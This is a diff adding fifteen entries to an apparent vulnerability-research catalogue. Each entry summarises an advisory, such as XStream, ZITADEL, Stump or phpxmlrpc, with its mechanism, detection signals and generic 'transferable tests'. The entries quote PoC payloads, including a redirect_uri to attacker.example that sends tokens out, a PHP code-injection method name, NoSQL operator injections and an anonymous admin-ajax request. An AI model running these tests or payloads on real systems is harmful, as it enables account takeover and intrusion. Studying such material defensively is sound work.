@@ -29253,3 +29253,183 @@ ERRATUM (same pass, append-only): the working request quoted in §17.1074 is `{"
 **Rule.** Trusted-type markers must be unforgeable (class/Symbol identity), never structural — JSON can shape any object.
 **Why it is a new general method.** Structural trusted-fragment acceptance as the injection primitive.
 **Reproduced by us:** no — UNVERIFIED.
+
+### §17.1192 - THE ALLOW-LIST IS HONOURED BY THE MAPPER AND SKIPPED BY ONE CONVERTER: THE RECORD CHILD'S `class=` ATTRIBUTE GOES STRAIGHT TO `Class.forName`, SO AN UNLISTED CLASS'S STATIC INITIALIZER RUNS BEFORE THE CONSTRUCTOR REJECTS IT (XStream RecordConverter, CVE-2026-154293, critical)
+
+**Source:** https://github.com/advisories/GHSA-4rrh-6742-m8j8 and https://github.com/tomasilluminati/security-research/blob/main/CVE-2026-154293/README.md — read 2026-12-18.
+**Also known as:** type-permission allow-list bypass via an alternate converter/resolver; record-converter Class.forName.
+**Mechanism.** Verbatim: "XStream's RecordConverter incorrectly bypasses the configured type-permission whitelist when deserializing XML into Java records on JDK 14+. It loads attacker-controlled classes directly using Class.forName() without validating them against the SecurityMapper allow-list." The child type is read from XML, handed to `classForName`, and `convertAnother` never repeats the check; the researcher shows an unlisted class rejected as a top-level object is initialised and constructed inside an allow-listed record, and a `String` field initialised another unlisted class before the constructor rejected the wrong type.
+**Detection signal.** XStream + an allow-list configured (`setupDefaultSecurity`/`allowTypes`); request XML where a child element carries `class=`; Java 14+ records in the graph; error text naming XStream / ForbiddenClassException at the top level only.
+**Impact.** PR:N/PR:L XML endpoint → arbitrary class load, static-initializer side effects, gadget chains → RCE as the service account.
+**Transferable test.** Confirm the unlisted class is rejected at top level, then put `class="<that class>"` on a field/child inside an allow-listed record: if the class loads (side effect, or the constructor's type mismatch is the first error), the converter bypasses the mapper.
+**Rule.** An allow-list is only as strong as every place that resolves a type name — any converter that calls `Class.forName` on request data is a second, unguarded resolver.
+**Why it is a new general method.** Allow-list enforcement assumed a single resolution path; a type-choice attribute inside an allow-listed container reaches a different converter that resolves names itself.
+**Reproduced by us:** no — UNVERIFIED.
+
+### §17.1193 - WHEN A REQUEST CARRIES TWO SELECTORS THAT SHOULD AGREE (PATH HANDLER vs QUERY `service=`), SEND A DISAGREEING PAIR: THE AUTHORIZATION DECISION READS ONE AND THE HANDLER IS CHOSEN BY THE OTHER (OpenGist, CVE-2026-155359, high 7.5)
+
+**Source:** https://github.com/advisories/GHSA-3fm5-xf9w-27vh and https://github.com/thomiceli/opengist/security/advisories/GHSA-9mjv-vm4v-484w — read 2026-12-18.
+**Also known as:** Git smart-HTTP service confusion; isPull vs isPush.
+**Mechanism.** Verbatim: "OpenGist chooses the Git handler from the HTTP path but decides whether a request is a read or write using either the path or the attacker-controlled service query parameter. A request to POST /{user}/{gist}.git/git-receive-pack?service=git-upload-pack is therefore classified as a pull while the selected handler remains receivePack ... Both isPull and isPush can be true for the same request. The anonymous-read fast path tests isPull and non-private visibility, then calls the path-selected route.handler(ctx). This bypasses handlePush".
+**Detection signal.** Two selectors in one request (path suffix + query `service=`/`action=`/`mode=`); two booleans derived from different inputs; an anonymous fast path before the credential check; a handler table keyed on the path.
+**Impact.** PR:N (default Git HTTP + anonymous gist read) → replace a public/unlisted gist's contents anonymously; integrity of anything consuming the gist.
+**Transferable test.** Take the write path and append the read service value (and vice versa); look for a state where both flags are true and the cheaper authorization branch runs the expensive handler.
+**Rule.** When two parts of a request answer the same question, the server must take both answers from one source — test the disagreeing pair.
+**Why it is a new general method.** Dual-selector confusion: authorization class read from a query parameter while dispatch was keyed on the path.
+**Reproduced by us:** no — UNVERIFIED.
+
+### §17.1194 - THE AUTHORIZE ENDPOINT HAS A TOKEN-PRINTING SWITCH NEXT TO `redirect_uri`: `generate_token=true` + AN ATTACKER URL MAILED THE VICTIM'S ACCESS AND REFRESH TOKENS TO THE ATTACKER (Stump, CVE-2026-155354, high 8.1)
+
+**Source:** https://github.com/advisories/GHSA-xpxc-c5jg-frgg and https://github.com/stumpapp/stump/security/advisories/GHSA-5j22-3mrq-ffx4 — read 2026-12-18.
+**Also known as:** OIDC open redirect with token issuance; generate_token mode.
+**Mechanism.** Verbatim: "The /auth/oidc/authorize endpoint accepted redirect_uri and generate_token from the query string, and carried them in a client-controlled state value without strict validation." PoC verbatim: `/api/v2/auth/oidc/authorize?generate_token=true&redirect_uri=https://attacker.example/c` → after login "The victim's browser lands on https://attacker.example/c with the access and refresh tokens in the URL".
+**Detection signal.** App-local authorize/login endpoints accepting `redirect_uri`, `returnUrl`, `next` from the query; a param that switches on first-party token issuance; tokens appearing as query/fragment params in the post-login Location; state that echoes request params.
+**Impact.** UI:R (victim completes login) → access + refresh tokens at attacker URL → account impersonation.
+**Transferable test.** Append `redirect_uri=<attacker URL>` plus guessed token-issuing switches (`generate_token=true`, `response_type=token`, `issue_token=1`) to the login/authorize endpoint and inspect the redirect Location after a test login for `access_token`/`refresh_token`.
+**Rule.** Open redirect becomes critical when the same endpoint also has a mode that prints tokens to the destination — look for the switch, not just the redirect.
+**Why it is a new general method.** RP-side token-printing mode + unvalidated redirect_uri as the token exfil channel.
+**Reproduced by us:** no — UNVERIFIED.
+
+### §17.1195 - THE AUTHORIZATION CONTEXT IS MUTABLE STATE INSIDE ONE REQUEST: A REQUEST VALUE SWITCHES THE SHARED ACL MANAGER TO ANOTHER ORG AND NEVER RESTORES IT, SO EVERY LATER CHECK USES THE OTHER TENANT'S POLICY (Velociraptor CVE-2026-142704, 8.7; sibling Revive Adserver CVE-2026-93706)
+
+**Source:** https://github.com/advisories/GHSA-rrr5-5j5f-jpmh (and docs.velociraptor.app/announcements/advisories/cve-2026-142704) — read 2026-12-18. Sibling: https://github.com/advisories/GHSA-h6hf-gr2g-mmf8 (CVE-2026-93706, HackerOne #4275437).
+**Also known as:** SwitchDefaultOrg leak; ambient account context; confused deputy by mid-request context switch.
+**Mechanism.** Verbatim: "The VQL function collect_client() accepts org_id. When set, it calls SwitchDefaultOrg() on the query's shared ServerACLManager before any validation and never restores it. Every later permission check in the same query ... is then evaluated against the other org's policy, while the operations themselves still run in the caller's current org." Revive sibling verbatim: "the access checks of a single request can be performed against different accounts, because the active account is automatically switched to the one owning each checked object."
+**Detection signal.** Multi-tenant products with an org/tenant/account switch inside a query language, workflow DSL or object-picker; a shared ACL manager on the request context; setters with no `finally` restore; a request with >1 access check; object pickers that "switch the active account".
+**Impact.** PR:H (low role in org A, higher in org B) → org-B privileges inside org A → endpoint command execution (Velociraptor); cross-agency object move/copy + campaign-name disclosure (Revive).
+**Transferable test.** Put the switching call first and the privileged operation second in one request; remove the switch and replay. If the second check's verdict flips, the context is ambient and mutable. Same test with per-object auto-switch in a product UI.
+**Rule.** An authorization context a request parameter can change mid-request is a confused deputy — look for the missing restore.
+**Why it is a new general method.** Ambient, mutable authorization context (org/account) rather than per-call principal — the check and the operation can run under different tenants.
+**Reproduced by us:** no — UNVERIFIED.
+
+### §17.1196 - A PERMISSION LIST IS AN ALTERNATIVES LIST: `READ_RESULTS` CO-LISTED WITH `DATASTORE_ACCESS` MEANS ANY-OF, SO A READER CERTIFICATE WROTE AND DELETED THE FILESTORE (Velociraptor CVE-2026-142705, 8.7)
+
+**Source:** https://github.com/advisories/GHSA-p5pg-c4gj-92wv (CVE-2026-142705) — read 2026-12-18.
+**Also known as:** OR-semantics permission annotation; checkToken alternatives.
+**Mechanism.** Verbatim: "Release 0.77.4 added two gRPC methods for the remote filestore, FSWriteBuffer and FSDelete. Their permission check lists READ_RESULTS next to DATASTORE_ACCESS, and checkToken treats the listed permissions as alternatives. A principal that only has READ_RESULTS, such as an API client certificate with the reader role, can therefore write, overwrite and delete files in the server's filestore."
+**Detection signal.** Any endpoint naming multiple permissions where one is read-scoped; a checker built as `any()`/OR; two permission names in one decorator; a "reader" role appearing in a write method's annotation; new methods added in a minor release.
+**Impact.** PR:L (READ_RESULTS only) → write/overwrite/delete filestore objects; plausibly tampering the tools/artifacts endpoints fetch (ours, not stated by the advisory).
+**Transferable test.** Call every multi-permission endpoint with a principal holding only the weakest listed permission — 200 proves OR; grep the route/permission table for read tokens beside write tokens.
+**Rule.** any-of vs all-of is a spec decision, not a default — test each element of a permission list alone.
+**Why it is a new general method.** Permission-list combinator semantics (OR) silently converting a read right into a write right.
+**Reproduced by us:** no — UNVERIFIED.
+
+### §17.1197 - THE OWNERSHIP CHECK AND THE WRITE ARE TWO QUERIES OVER THE SAME OPERATOR-CAPABLE INPUT: A MONGO OPERATOR OBJECT SATISFIES THE CHECK ON YOUR DOCUMENT AND `findOneAndUpdate` OVERWRITES THE VICTIM'S (Rocket.Chat CVE-2026-155369, 7.1)
+
+**Source:** https://github.com/advisories/GHSA-582c-4gjm-g593 (CVE-2026-155369) — read 2026-12-18.
+**Also known as:** NoSQL operator injection with check/write divergence; BOLA write via integrationId.
+**Mechanism.** Verbatim: "allows authenticated users with manage-own integrations permissions to modify other users' integrations by passing MongoDB operator objects as integrationId. Attackers can supply operators like $ne or $regex so the ownership check matches their own integration while findOneAndUpdate overwrites another user's token, URLs, target channel and script."
+**Detection signal.** Mongo/Mongoose id fields accepting objects or bracket arrays (`$ne`, `$gt`, `$regex` where a string is expected); `findOne({_id: <param>, ...ownership})` for the check followed by `findOneAndUpdate({_id: <param>})`; "manage-own" ownership-scoped permissions; 500 CastError or 200 on a non-string id.
+**Impact.** PR:L (manage-own-integrations) → overwrite another user's integration token, URLs, channel and script (BOLA write on secret-bearing config).
+**Transferable test.** Replace the id with `[$ne]=x`, `[$regex]=^`, `[$gt]=`, and a JSON object; if the call reports success without changing your own object, compare another user's object before/after.
+**Rule.** When ownership check and write are two queries over the same operator-capable input, one operator can satisfy the check on your document and redirect the write to another's.
+**Why it is a new general method.** The check and the write bind the same attacker-controlled filter to different documents — NoSQL injection escalating to BOLA write.
+**Reproduced by us:** no — UNVERIFIED.
+
+### §17.1198 - A NONCE PRINTED TO LOGGED-OUT VISITORS GATES NOTHING, AND WHEN THE REQUEST ALSO CHOOSES THE TEMPLATE AND THE "DISPLAYED USER", ANY ANONYMOUS CALLER RENDERS ANOTHER MEMBER'S SCREEN (BuddyPress BP Nouveau, HackerOne #3934220, CVE-2020-37233, low)
+
+**Source:** https://hackerone.com/reports/3934220 (disclosed 2026-12-18) — read 2026-12-18.
+**Also known as:** nopriv admin-ajax template loader; public nonce; displayed-user context from Referer/canonicalUrl.
+**Mechanism.** Verbatim: "Four BP Nouveau AJAX actions are registered with 'nopriv' => true and all of them route to the single handler bp_nouveau_ajax_object_template_loader() ... That handler lets the request body choose which template to render ($_POST['template']), and bp_core_set_ajax_uri_globals() lets the request choose the BuddyPress 'displayed user' context ($_POST['canonicalUrl'], or just the Referer: header). The only gate in between is wp_verify_nonce(...) — and BuddyPress prints those nonces into var BP_Nouveau = {...} on every front-end BuddyPress page for logged-out visitors". PoC: `POST /wp-admin/admin-ajax.php -d "action=activity_filter&object=notifications&nonce=40397ec19e&template=member_notifications&scope=all&canonicalUrl=http://127.0.0.1:8322/members/bob/"`.
+**Detection signal.** `admin-ajax.php` actions registered `nopriv`; a nonce localized to anonymous pages; `$_POST['template']` in a switch; a displayed-user global set from Referer/canonicalUrl; loop templates with no capability check.
+**Impact.** PR:N (anonymous) → any member's private notifications and friendship requests; site-wide without a context.
+**Transferable test.** Take the nonce from the page's JS blob, POST to each nopriv action with every `template=` value you can read in the plugin source and a `canonicalUrl`/`Referer` naming another member.
+**Rule.** A nonce is a CSRF token, not an identity — if it is printed to logged-out visitors it gates nothing, and a template/context selector chosen by the body is an access decision the handler never made.
+**Why it is a new general method.** Public nonce + caller-chosen render target and identity context on an unauthenticated AJAX dispatcher.
+**Reproduced by us:** no — UNVERIFIED.
+
+### §17.1199 - THE CREATE PATH APPLIED A CALLER-SUPPLIED ROLE LIST WITHOUT SCOPE VALIDATION: `admins[].roles: ["IAM_OWNER"]` AT PROJECT CREATION GRANTED INSTANCE ADMIN (ZITADEL CVE-2026-155594, critical 9.9)
+
+**Source:** https://github.com/advisories/GHSA-7399-rcxr-qgm4 (repo https://github.com/zitadel/zitadel/security/advisories/GHSA-qx3g-qf45-rmvq) — read 2026-12-18.
+**Also known as:** unvalidated initial-administrator role list; create-path role validation gap.
+**Mechanism.** Verbatim: "The project-creation endpoint (POST /management/v1/projects) accepted arbitrary values in the admins[].roles field without validating that they are project-scoped roles. Because the resulting membership resolves to iam.* or system.* permissions, affected Admin API and System API endpoints honored it as though the caller held those roles instance-wide." And: "the project-creation path applied the requested member roles directly, skipping the role validation that the ordinary project-member endpoint enforces" — "The ordinary project-member endpoint (POST /management/v1/projects/{id}/members) is not affected: it rejects roles that are not project roles."
+**Detection signal.** A create/POST endpoint that accepts a nested member list with role strings (`admins[]`, `members[]`, `owners[]`, `roles[]`); a sibling membership endpoint that validates role names while create does not; instance/system-scoped role names accepted on a tenant-scoped object; role names in a body the UI never offers.
+**Impact.** PR:L (ORG_PROJECT_CREATOR or org owner in any org; self-registration gives an org owner by default) → IAM_OWNER gives instance-admin over every org incl. cross-org data export; SYSTEM_OWNER reaches the System API "up to and including deletion of the instance".
+**Transferable test.** Send the highest role name you know (`admin`, `owner`, `IAM_OWNER`, `superuser`, `root`) in the create endpoint's member list and compare with the same grant through the membership endpoint; then create-then-read and PATCH the same field on an existing object. Create accepting what members/ rejects is the bypass.
+**Rule.** Role validation written on the membership endpoint is not enforced on the create path — test the initial-administrator field separately.
+**Why it is a new general method.** Same-object role validation is enforced on one code path (UPDATE/membership) and skipped on another (CREATE) even though both create the same membership.
+**Reproduced by us:** no — UNVERIFIED.
+
+### §17.1200 - THE CREATE TOOK A SELF-CHOSEN PRIMARY KEY AND CHECKED UNIQUENESS ONLY INSIDE THE CALLER'S ORGANIZATION: A SERVICE USER OR PROJECT CREATED WITH A VICTIM'S ID ATTACHED TO THE VICTIM'S IDENTITY (ZITADEL CVE-2026-155597 9.6 / CVE-2026-155592 9.9)
+
+**Source:** https://github.com/advisories/GHSA-gr5p-5qpq-ww47 + https://github.com/zitadel/zitadel/security/advisories/GHSA-68mv-8rxc-2rrr (CVE-2026-155597) and https://github.com/advisories/GHSA-gvrj-2vm5-8jwx + https://github.com/zitadel/zitadel/security/advisories/GHSA-5gr8-8wfj-3rhc (CVE-2026-155592) — read 2026-12-18.
+**Also known as:** chosen-ID create collision; cross-organization PK collision; create-with-existing-id takeover.
+**Mechanism.** Verbatim (user): "ZITADEL lets an administrator create a service user with a self-chosen user ID, through the Management API (POST /management/v1/users/machine, field userId) or the User API v2 (POST /v2/users/new, field userId). When such an ID was supplied, ZITADEL only checked that no user with that ID existed in the caller's own organization... The new record was attached to the existing user's identity... and a personal access token issued for it from that organization authenticated as the existing user, with all of that user's roles." Verbatim (project): "create a project with a self-chosen project ID, through the Project API v2 (CreateProject, field projectId) or the Project API v2beta (POST /v2beta/projects, field id)... only checked that no project with that ID existed in the caller's own organization... the attacker's organization could manage that project and its applications as if it owned them."
+**Detection signal.** A create endpoint accepting an id field (`id`, `userId`, `projectId`, `uuid`, `_id`) that looks server-generated; the response echoing your chosen id; "not found"/uniqueness phrased per org or tenant; create returning 200 for an id you cannot GET/LIST (200 on write + 403 on read); one shared namespace across organizations.
+**Impact.** PR:L (user-managing admin in any org, or project-creating admin; org self-registration default on) → user carrier: issue a PAT/key/client secret or IdP link as any user id incl. IAM_OWNER, lock the real user out; project carrier: OIDC redirect URI change, role minting, delete the project, lock the owning org out.
+**Transferable test.** For every create endpoint re-create passing an id you already know belongs to another tenant (your second account, a token `aud`, an id in an invitation/audit row). 200 and usable under the attacker tenant ⇒ uniqueness is tenant-scoped; then issue a credential for that id and PATCH its config.
+**Rule.** A self-chosen primary key is a claim on an identity — uniqueness belongs to the instance, not the tenant.
+**Why it is a new general method.** CREATE accepting an existing primary key with per-tenant uniqueness is a distinct primitive from IDOR-on-read or client-supplied-id injection: the write binds the existing record to the attacker's tenant.
+**Reproduced by us:** no — UNVERIFIED.
+
+### §17.1201 - THE "RETURN THE CODE IN THE RESPONSE" MODE WAS TREATED AS SELF-SERVICE AND SKIPPED `user.write`: `{"returnCode":{}}` ON `POST /v2/users/{userId}/password_reset` HANDED THE PLAINTEXT RESET CODE TO ANY APP OPERATOR HOLDING THE VICTIM'S AUDIENCE-BEARING TOKEN (ZITADEL CVE-2026-155595, high 7.3)
+
+**Source:** https://github.com/advisories/GHSA-x3c7-q82w-jq3p (repo https://github.com/zitadel/zitadel/security/advisories/GHSA-6hq4-74jm-4hj4) — read 2026-12-18.
+**Also known as:** returnCode reset-code leak; in-band secret return exempted from privilege check; audience-bearing token escalation.
+**Mechanism.** Verbatim: "ZITADEL's User Service v2 API allowed a user to retrieve a password-reset code for their own account in plaintext without holding the user.write permission. Because an access token issued to any application through a normal OIDC sign-in can carry the ZITADEL API audience, an application operator who obtains such a token — after a victim signs in to their application — could read the victim's reset code directly from the API response and use it to set a new password for the victim's account." "the 'return the code in the response' mode was treated as self-service and skipped the user.write requirement, unlike the equivalent email- and phone-code endpoints, which already restrict in-band code return to privileged callers." Shape: `POST /v2/users/{userId}/password_reset` with `{"returnCode":{}}`, then `POST /v2/users/{userId}/password` with the code.
+**Detection signal.** A reset-initiate endpoint with a delivery flag/enum (`returnCode`, `return_code`, `deliver=api`, `mode=code`) while the email/SMS siblings enforce a permission; IdP tokens issued to third-party apps carrying the IdP's own API audience; API responses containing `code`/`token`/`secret`.
+**Impact.** PR:L (app operator in the same instance + victim token with `urn:zitadel:iam:org:project:id:zitadel:aud`) → plaintext code → new password → persistent account access even for accounts with no local password.
+**Transferable test.** With your own token from a client app call the reset-initiate endpoint for your own user with every delivery flag you can find; compare the authorization demanded against the email/SMS siblings; then repeat for a second user in another org with the same token.
+**Rule.** A "self-service" exemption must be tested on the in-band-return switch — the sibling endpoints already treat the code as a credential.
+**Why it is a new general method.** A delivery-mode flag turns a recovery endpoint into a secret-returning API, and the privilege check was scoped to the channel rather than the mode.
+**Reproduced by us:** no — UNVERIFIED.
+
+### §17.1202 - THE CLIENT CODE-GENERATED A WRAPPER OUT OF THE SERVER'S `system.listMethods` NAMES AND EVAL'D IT: A METHOD NAME WITH A SINGLE QUOTE + PHP CODE EXECUTED IN THE APP THAT WRAPS A MALICIOUS XML-RPC SERVER (phpxmlrpc `Wrapper::buildWrapMethodSource`, CVE-2026-155645, critical 8.1)
+
+**Source:** https://github.com/advisories/GHSA-5qcp-7vg8-p7hj (repo https://github.com/gggeek/phpxmlrpc/security/advisories/GHSA-6mvh-rhx6-3rpp) — read 2026-12-18.
+**Also known as:** remote-method-name codegen injection; server-controlled identifier into eval'd PHP.
+**Mechanism.** Verbatim: "The php code generated by methods Wrapper::buildWrapMethodSource and Wrapper::wrapXmlrpcMethod is susceptible to code injection via usage of malevolent data in the $methodName argument. As the $methodName argument is often passed in with data gathered from a remote server using the system.listMethods xml-rpc call, a malicious or MITM'd server could return a method name that would result in arbitrary php execution when the generated code is then executed." PoC name from the advisory: `x');}} file_put_contents('/tmp/PWNED','rce'); class Z { function a(){//`. Wrapper API is "not used by default by either the phpxmlrpc Client or Server components. It is used by the Debugger component to generate, but not execute, sample php code"; workaround `method_filter` blocks names with single quote/backslash.
+**Detection signal.** A client library generating source from remote metadata (XML-RPC `system.listMethods`, WSDL operation names, JSON-RPC method lists, GraphQL/OpenAPI field names); `eval(` / `create_function` / `assert(` on a generated string; a wrapper/codegen/stub feature; an allow-list option mentioning quotes.
+**Impact.** RCE in the app that wraps a server it does not control (or an interceptable one); supply-chain reach to callers of that app.
+**Transferable test.** Run the wrapper/codegen against a local fake server returning one method name containing `'`, `\`, `)`, `//` and a marker write; if the marker appears or the generated code holds your characters, test every SDK that generates code from remote metadata.
+**Rule.** Remote metadata is not code — but if a generator emits code from it, one quote in a name is an injection into the generator.
+**Why it is a new general method.** Client-side (not server-side) code generation from a REMOTE SERVER's reply, then eval — a third-party/supply-chain code-injection primitive.
+**Reproduced by us:** no — UNVERIFIED.
+
+### §17.1203 - THE REDIRECT LIVES ON THE SHARED WILDCARD DOMAIN AND ITS ROUTER RAN AT PRIORITY 1100 AGAINST THE VICTIM RESOURCE'S 100 — BEFORE RESOURCE AUTHENTICATION: ANY ORG ADMIN CLAIMED ANY OTHER ORG'S (AND THE DASHBOARD'S) HOSTNAME AND 307'D EVERY VISITOR (Pangolin CVE-2026-155668, high 8.5)
+
+**Source:** https://github.com/advisories/GHSA-9x8g-qvw7-phgr (repo https://github.com/fosrl/pangolin/security/advisories/GHSA-8545-x36p-gq22, measured 2026-11-18) — read 2026-12-18.
+**Also known as:** domain-attached redirect hostname claim; redirect router priority before resource auth; shared wildcard namespace collision.
+**Mechanism.** Verbatim: "An admin of one organization takes over routing for another organization's hostname, and for the instance's dashboard hostname: every request to the victim host receives a 307 to a destination the attacker chose, with the original path and query string appended, before the victim's resource or authentication is consulted... No organization-boundary check runs on the redirect's listen host." Measured: "redirect routers at priority 1100 beside the victim's resource routers at priority 100... a request carrying the resource's own access token in the query had been served with 200 before the redirect existed, then returned 307 with the token in the Location". Remediation: a host-scoped uniqueness check across resources, siteResources, loginPage and the dashboard host (or lower priority than the resource router).
+**Detection signal.** A multi-tenant proxy/tunnel/zero-trust product with a shared wildcard domain; a redirect or catch-all rule taking a listen host without a cross-tenant uniqueness query; router priority numbers in config; "host in use" errors only for hosts under your own domain.
+**Impact.** PR:L (admin of any org) → 307 of another org's hostname and the dashboard host to attacker content, with path+query appended → phishing on a first-party hostname and theft of query-borne credentials (resource access token, share links).
+**Transferable test.** As admin of tenant B create a redirect naming tenant A's hostname and the dashboard host pointing at your listener; send one request with a canary path and query. Your listener logging it is the claim.
+**Rule.** Hostname ownership must be one namespace across resources, login pages, dashboard and redirects — and check the evaluate order (priority).
+**Why it is a new general method.** A router rule on a shared wildcard host evaluated before resource authentication, with hostname ownership not globally unique.
+**Reproduced by us:** no — UNVERIFIED.
+
+### §17.1204 - THE HOMEPAGE-SWAP PATH CALLED `unsetHomepage()` WITH `overrideAccess: true` BEFORE THE MAIN REQUEST'S ACCESS CHECK COMPLETED: AN UNAUTHORISED PATCH STILL FIRED A PRIVILEGED SECONDARY WRITE (payload-puck CVE-2026-155672, medium 5.4)
+
+**Source:** https://github.com/advisories/GHSA-5f7g-jvr9-r4m8 (repo https://github.com/delmaredigital/payload-puck/security/advisories/GHSA-cphw-vvv5-c8p7) — read 2026-12-18.
+**Also known as:** side-effect-before-authorization; overrideAccess helper write; privileged secondary local-API call.
+**Mechanism.** Verbatim: "For PATCH /api/puck/:collection/:id with swapHomepage=true and isHomepage=true, the handler finds the existing homepage and calls unsetHomepage() before performing the protected target update. The helper calls payload.update() with overrideAccess: true and without the caller's req, bypassing collection access for that secondary operation... If the main request is later rejected by collection access, the secondary homepage-state update has already reached the local API under a different access-control boundary." Fix: "The caller request and overrideAccess: false should be applied to every local API operation reachable from the endpoint. Authorization should complete before any homepage state is changed."
+**Detection signal.** Headless-CMS/admin plugins with a "swap"/"set unique"/"highlight"/"featured" flag in an update body; a helper calling the local API with `overrideAccess: true` (Payload), `bypassPermissions`, `sudo`, or no `req`; two updates per request; access checks not awaited before side effects; a 403 response while a related flag changed.
+**Impact.** PR:L (authenticated user without update permission) → homepage flag cleared → site without its designated homepage; escalate in your head: any helper writing attacker-influenced fields with elevated access is an unauthorised write.
+**Transferable test.** For every update endpoint with a secondary side effect (homepage/slug uniqueness/featured flag/ownership transfer), replay as a user lacking update permission and read the related state before/after; grep for `overrideAccess: true` in helper paths.
+**Rule.** Authorization must run before side effects, and an elevated helper must carry the caller's request — otherwise the 403 is cosmetic.
+**Why it is a new general method.** An in-code ordering defect: a privileged secondary write completes before the handler's own authorization decision.
+**Reproduced by us:** no — UNVERIFIED.
+
+### §17.1205 - THE CACHE-KEY BUILDER LOOKED THE FIELD UP BY NAME AND THE FIRST MATCH WAS AN ALIASED SIBLING: `{ a: post(id:"1") {...} post(id:"2") {...} }` STORED `post(id:"2")` UNDER `post(id:"1")`'S KEY AND SERVED IT TO EVERY LATER CALLER (graphql-ruby-fragment_cache CVE-2026-155643, medium 6.5)
+
+**Source:** https://github.com/advisories/GHSA-h956-gmc5-378p (https://github.com/DmitryTsepelev/graphql-ruby-fragment_cache/pull/146) — read 2026-12-18.
+**Also known as:** aliased-sibling cache key confusion; GraphQL fragment cache poisoning.
+**Mechanism.** Verbatim: "builds fragment cache keys from an aliased sibling field's arguments when an unaliased field of the same name follows it. Any GraphQL API client can send queries pairing aliased and unaliased fields with different arguments to poison cache entries served to other users or read data cached under other keys." PR: "A cached field could get the cache key of a different field in the same query... { a: post(id:"1"){title body} post(id:"2"){title body} }. To build the key for post, the gem looked up the field by its name. That lookup also matched a: post(id:"1"), and the arguments were taken from the first match. So the result for post(id:"2") was stored under the key for post(id:"1"). Every later request for post(id:"1") then received post 2. The same mix-up happened on reads."
+**Detection signal.** GraphQL with field-level/fragment caching; aliases alongside unaliased fields of the same name; duplicate field names with different arguments in one query; a key builder resolving a field by name across the selection set.
+**Impact.** Any GraphQL client → one client replaces the cached result other clients receive, or reads data cached under another key (cross-user read where the field is user-scoped).
+**Transferable test.** Send the same cached field twice — aliased with different args first, unaliased second — then fetch the first args' field alone; a changed answer means the key comes from a name lookup. Try the reverse order too.
+**Rule.** A cache key must be derived from the exact field node (alias + args), never from a name lookup across the selection set.
+**Why it is a new general method.** Positional GraphQL cache-key confusion via alias handling — a field-level fragment cache keyed by name lookup rather than by the response-path node.
+**Reproduced by us:** no — UNVERIFIED.
+
+### §17.1206 - THE PORTLET IS ADDRESSED BY `p_p_id` IN THE QUERY: CALLING `com_liferay_journal_web_portlet_JournalPortlet` DIRECTLY ON THE PUBLIC SITE RETURNED INTERNAL DRAFTS/REJECTED SUBMISSIONS AND THE CONTENT-CREATION PANEL (globe.gov Liferay Journal, Bugcrowd P2, disclosed 2026-12-11)
+
+**Source:** https://bugcrowd.com/disclosures/a52f5467-ee6f-49f6-b020-945e896d2b8e/improper-access-control-leading-to-unauthorized-access-to-user-content-and-administrative-interface (NASA VDP, target https://globe.gov/, reporter dencent444, P2, disclosed 2026-12-11) — read 2026-12-18.
+**Also known as:** Liferay portlet direct invocation; p_p_id auth bypass; portal widget addressing.
+**Mechanism.** Verbatim: "A Broken Access Control vulnerability in the Liferay Journal portlet on globe.gov allowed unauthenticated users to access an internal content management interface (com_liferay_journal_web_portlet_JournalPortlet). By accessing the exposed portlet endpoint with specific query parameters, an unauthorized user could: Access Non-Public Data: View all user-submitted research reports, including internal drafts, unapproved entries, and rejected submissions. Privilege Escalation / Content Integrity Risk: Navigate to the restricted content creation panel (New), exposing options to create GLOBE publications, Basic Web Content, and raw HTML blocks". The exact URL is not published by the report; the Liferay convention is `p_p_id=com_liferay_journal_web_portlet_JournalPortlet` plus `p_p_lifecycle`/`p_p_state`/`p_p_mode` (ours).
+**Detection signal.** Liferay (or another portal/portlet product) — `p_p_id=`, `p_p_lifecycle=`, `p_p_state=` in URLs or forms; `_com_liferay_*_portlet` ids readable in page source; a content-management portlet on a public site; an HTML page returned with no session; a missing-role error vs a rendered list.
+**Impact.** PR:N (anonymous) → non-public submissions (drafts, rejected rows) + a content-creation panel incl. raw HTML blocks — unsigned content publication/defacement path; the reporter's P2.
+**Transferable test.** On any Liferay site collect `p_p_id` values from page sources (especially `com_liferay_*_web_portlet_*`), request each on the public host with no session, and look for 200 HTML with list/table data or an add/edit form; same for any framework whose widgets are parameter-addressed.
+**Rule.** If a widget/admin component is addressable by a query parameter, the page's auth is not its auth.
+**Why it is a new general method.** Portal portlet addressing by request parameter re-invokes a component outside the page controller that enforced authentication.
+**Reproduced by us:** no — UNVERIFIED.
